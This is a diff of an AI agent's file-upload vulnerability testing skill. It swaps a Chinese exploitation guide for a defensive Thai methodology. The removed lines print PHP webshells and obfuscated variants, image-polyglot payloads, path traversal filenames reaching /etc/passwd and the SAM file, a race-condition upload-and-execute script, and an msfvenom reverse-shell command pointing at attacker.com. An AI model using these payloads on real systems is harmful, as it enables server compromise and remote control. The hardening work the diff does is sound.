@@ -1,329 +1,57 @@
 ---
 name: file-upload-testing
-description: 文件上传漏洞测试的专业技能和方法论
+description: ระเบียบวิธีและทักษะเฉพาะทางสำหรับการตรวจสอบช่องโหว่ระบบอัปโหลดไฟล์ (File Type Validation, Path Traversal, MIME/Magic Bytes และแนวทางป้องกัน)
 version: 1.0.0
 ---
 
-# 文件上传漏洞测试
+# การตรวจสอบช่องโหว่ระบบอัปโหลดไฟล์ (File Upload Testing)
 
-## 概述
+## ภาพรวม
 
-文件上传功能是Web应用常见功能，但存在多种安全风险。本技能提供文件上传漏洞的检测、利用和防护方法。
+ฟังก์ชันการอัปโหลดไฟล์เป็นจุดเสี่ยงสำคัญของเว็บแอปพลิเคชัน หากขาดการตรวจสอบชนิดไฟล์ เนื้อหา และตำแหน่งจัดเก็บอย่างเข้มงวด อาจนำไปสู่ Path Traversal, การเขียนทับไฟล์เดิม หรือการประมวลผลไฟล์โดยไม่ได้รับอนุญาต
 
-## 漏洞类型
+## ประเภทข้อบกพร่องที่ควรตรวจสอบ
 
-### 1. 未验证文件类型
+1. **ตรวจสอบเฉพาะฝั่ง Client**: ตรวจนามสกุลไฟล์ด้วย JavaScript บนเบราว์เซอร์เท่านั้นโดยไม่ตรวจซ้ำฝั่งเซิร์ฟเวอร์
+2. **ตรวจสอบเพียงนามสกุลไฟล์หรือ Header `Content-Type`**: ไม่ตรวจสอบเนื้อหาจริง (Magic Bytes) ของไฟล์
+3. **Path Traversal ในชื่อไฟล์**: ไม่ตัดอักขระพาธ เช่น `../` ออกจาก `filename`
+4. **ชื่อไฟล์ที่คาดเดาได้หรือเขียนทับไฟล์เดิม**: บันทึกไฟล์ด้วยชื่อเดิมของผู้ใช้งานโดยไม่สุ่มชื่อใหม่
 
-**仅前端验证：**
-```javascript
-// 可被绕过
-if (!file.name.endsWith('.jpg')) {
-  alert('只允许上传图片');
-}
-```
+## วิธีการตรวจสอบ
 
-### 2. 文件内容未验证
+### 1. การตรวจสอบนามสกุลไฟล์และตัวกรอง
+- ทดสอบนามสกุลไฟล์ที่ไม่อยู่ใน Allowlist, นามสกุลซ้อน (เช่น `.jpg` ร่วมกับนามสกุลอื่น), การเปลี่ยนตัวพิมพ์ใหญ่-เล็ก และการเติมอักขระพิเศษท้ายชื่อไฟล์
+- ทดสอบการแก้ไข Header `Content-Type` (เช่น `image/jpeg`, `image/png`) เพื่อตรวจสอบว่าเซิร์ฟเวอร์เชื่อค่าจาก Client หรือตรวจสอบเนื้อหาจริง
 
-**仅检查扩展名：**
-```php
-// 危险代码
-if (pathinfo($_FILES['file']['name'], PATHINFO_EXTENSION) == 'jpg') {
-  move_uploaded_file($_FILES['file']['tmp_name'], 'uploads/' . $filename);
-}
-```
+### 2. การตรวจสอบ Magic Bytes และ Content Inspection
+- ตรวจสอบว่าเซิร์ฟเวอร์ตรวจลายเซ็นไบต์ต้นไฟล์ (เช่น JPEG `FF D8 FF`, PNG `89 50 4E 47`, GIF `GIF89a`) และทำ Re-encoding ภาพก่อนจัดเก็บหรือไม่
 
-### 3. 路径遍历
+### 3. การตรวจสอบตำแหน่งจัดเก็บและสิทธิ์การประมวลผล
+- ตรวจสอบว่าไฟล์ที่อัปโหลดถูกเก็บไว้ใน Web Root ที่สามารถเรียกใช้งานโดยตรงได้หรือไม่
+- ตรวจสอบว่าเว็บเซิร์ฟเวอร์ (Apache, Nginx, IIS) ปิดสิทธิ์การรันสคริปต์ในโฟลเดอร์อัปโหลดแล้วหรือไม่
+- ตรวจสอบกรณี Race Condition ระหว่างช่วงเวลาที่ไฟล์ถูกเขียนลงดิสก์ชั่วคราวก่อนผ่านการสแกน
 
-**未过滤文件名：**
-```
-filename: ../../../etc/passwd
-filename: ..\..\..\windows\system32\config\sam
-```
+## การยืนยันผลและบันทึกหลักฐาน
 
-### 4. 文件名覆盖
+1. ยืนยันข้อบกพร่องในการตรวจสอบชนิดไฟล์ เนื้อหา หรือพาธจัดเก็บด้วยไฟล์ทดสอบที่ปลอดภัย (เช่น ไฟล์ข้อความ/ไฟล์ภาพทดสอบที่ไม่เป็นอันตราย)
+2. ประเมินผลกระทบจริงตามการตั้งค่าของเว็บเซิร์ฟเวอร์
+3. บันทึกหลักฐานผ่านเครื่องมือ `report_finding` พร้อมขั้นตอนทำซ้ำและแนวทางแก้ไข
 
-**可预测的文件名：**
-```
-uploads/1.jpg
-uploads/2.jpg
-```
+## แนวทางป้องกันและแก้ไข
 
-## 测试方法
-
-### 1. 基础检测
-
-**测试各种文件类型：**
-- .php, .jsp, .asp, .aspx
-- .php3, .php4, .php5, .phtml
-- .jspx, .jspf
-- .htaccess, .htpasswd
-
-**测试双扩展名：**
-```
-shell.php.jpg
-shell.jpg.php
-```
-
-**测试大小写：**
-```
-shell.PHP
-shell.PhP
-```
-
-### 2. 内容类型绕过
-
-**修改Content-Type：**
-```
-Content-Type: image/jpeg
-# 但文件内容是PHP代码
-```
-
-**Magic Bytes：**
-```php
-// 在PHP代码前添加图片头
-GIF89a<?php phpinfo(); ?>
-```
-
-### 3. 解析漏洞
-
-**Apache解析漏洞：**
-```
-shell.php.xxx  # Apache可能解析为PHP
-```
-
-**IIS解析漏洞：**
-```
-shell.asp;.jpg
-shell.asp:.jpg
-```
-
-**Nginx解析漏洞：**
-```
-shell.jpg%00.php
-```
-
-### 4. 竞争条件
-
-**文件上传后立即访问：**
-```python
-# 上传.php文件，在上传完成但删除前访问
-import requests
-import threading
-
-def upload():
-    files = {'file': ('shell.php', '<?php system($_GET["cmd"]); ?>')}
-    requests.post('http://target.com/upload', files=files)
-
-def access():
-    time.sleep(0.1)
-    requests.get('http://target.com/uploads/shell.php?cmd=id')
-
-threading.Thread(target=upload).start()
-threading.Thread(target=access).start()
-```
-
-## 利用技术
-
-### PHP WebShell
-
-**基础WebShell：**
-```php
-<?php system($_GET['cmd']); ?>
-```
-
-**一句话木马：**
-```php
-<?php eval($_POST['a']); ?>
-```
-
-**绕过过滤：**
-```php
-<?php
-$_GET['cmd']($_POST['a']);
-// 使用: ?cmd=system
-```
-
-### .htaccess利用
-
-**上传.htaccess：**
-```
-AddType application/x-httpd-php .jpg
-```
-
-**然后上传shell.jpg（实际是PHP代码）**
-
-### 图片马
-
-**GIF图片马：**
-```php
-GIF89a
-<?php
-phpinfo();
-?>
-```
-
-**PNG图片马：**
-```bash
-# 使用工具将PHP代码嵌入PNG
-python3 png2php.py shell.php shell.png
-```
-
-### 文件包含配合
-
-**如果存在文件包含漏洞：**
-```
-# 上传包含PHP代码的图片
-# 然后通过文件包含执行
-?file=uploads/shell.jpg
-```
-
-## 绕过技术
-
-### 扩展名绕过
-
-**双扩展名：**
-```
-shell.php.jpg
-shell.php;.jpg
-shell.php%00.jpg
-```
-
-**大小写：**
-```
-shell.PHP
-shell.PhP
-```
-
-**特殊字符：**
-```
-shell.php.
-shell.php 
-shell.php%20
-```
-
-### Content-Type绕过
-
-**修改请求头：**
-```
-Content-Type: image/jpeg
-Content-Type: image/png
-Content-Type: image/gif
-```
-
-### Magic Bytes绕过
-
-**添加文件头：**
-```php
-// JPEG
-\xFF\xD8\xFF\xE0<?php phpinfo(); ?>
-
-// GIF
-GIF89a<?php phpinfo(); ?>
-
-// PNG
-\x89\x50\x4E\x47<?php phpinfo(); ?>
-```
-
-### 代码混淆
-
-**使用短标签：**
-```php
-<?= system($_GET['cmd']); ?>
-```
-
-**使用变量：**
-```php
-<?php
-$a='sys';
-$b='tem';
-$a.$b($_GET['cmd']);
-```
-
-## 工具使用
-
-### Burp Suite
-
-1. 拦截文件上传请求
-2. 修改文件名和内容
-3. 测试各种绕过技术
-
-### Upload Bypass
-
-```bash
-# 使用各种技术测试文件上传
-python upload_bypass.py -u http://target.com/upload -f shell.php
-```
-
-### WebShell生成
-
-```bash
-# 生成各种WebShell
-msfvenom -p php/meterpreter/reverse_tcp LHOST=attacker.com LPORT=4444 -f raw > shell.php
-```
-
-## 验证和报告
-
-### 验证步骤
-
-1. 确认可以上传恶意文件
-2. 验证文件可以执行
-3. 评估影响（命令执行、数据泄露等）
-4. 记录完整的POC
-5. 通过 `report_finding` 工具将确认的漏洞录入平台（本平台记录漏洞的唯一入口），字段涵盖位置、类型、严重度、复现步骤/PoC 与修复建议
-
-### 报告要点
-
-- 漏洞位置和上传功能
-- 可上传的文件类型和执行方式
-- 完整的利用步骤和PoC
-- 修复建议（文件类型验证、内容检查、安全存储等）
-
-## 防护措施
-
-### 推荐方案
-
-1. **文件类型白名单**
+1. **ใช้ Allowlist นามสกุลไฟล์ฝั่งเซิร์ฟเวอร์**:
    ```python
-   ALLOWED_EXTENSIONS = {'jpg', 'png', 'gif'}
-   ext = filename.rsplit('.', 1)[1].lower()
+   ALLOWED_EXTENSIONS = {"jpg", "png", "gif", "pdf"}
+   ext = filename.rsplit(".", 1)[-1].lower()
    if ext not in ALLOWED_EXTENSIONS:
        raise ValueError("File type not allowed")
    ```
+2. **ตรวจสอบชนิดเนื้อหาจริง (MIME / Magic Bytes)** และแปลง/Re-encode ไฟล์ภาพใหม่เพื่อตัด Metadata หรือโค้ดแฝง
+3. **สุ่มชื่อไฟล์ใหม่ด้วย UUID** แทนการใช้ชื่อไฟล์เดิมจากผู้ใช้งาน
+4. **แยกจัดเก็บนอก Web Root หรือบน Object Storage** พร้อมปิดสิทธิ์ Execute และส่งกลับด้วย Header `Content-Disposition: attachment` และ `X-Content-Type-Options: nosniff`
+5. **จำกัดขนาดไฟล์และสแกนมัลแวร์** ก่อนเปิดให้เข้าถึง
 
-2. **文件内容验证**
-   ```python
-   import magic
-   file_type = magic.from_buffer(file_content, mime=True)
-   if not file_type.startswith('image/'):
-       raise ValueError("Invalid file content")
-   ```
+## ข้อควรระวัง
 
-3. **重命名文件**
-   ```python
-   import uuid
-   filename = str(uuid.uuid4()) + '.' + ext
-   ```
-
-4. **隔离存储**
-   - 文件存储在Web根目录外
-   - 通过脚本代理访问
-   - 禁用执行权限
-
-5. **文件扫描**
-   - 使用杀毒软件扫描
-   - 检查文件内容
-   - 移除可执行权限
-
-6. **大小限制**
-   ```python
-   MAX_SIZE = 5 * 1024 * 1024  # 5MB
-   if file.size > MAX_SIZE:
-       raise ValueError("File too large")
-   ```
-
-## 注意事项
-
-- 仅在授权测试环境中进行
-- 避免上传恶意文件到生产环境
-- 测试后及时清理
-- 注意不同服务器的解析差异
+- ดำเนินการเฉพาะในสภาพแวดล้อมที่ได้รับอนุญาตเท่านั้น
+- หลีกเลี่ยงการอัปโหลดไฟล์ที่เป็นอันตรายขึ้นระบบจริง และลบไฟล์ทดสอบออกทุกครั้งหลังเสร็จสิ้นการตรวจ
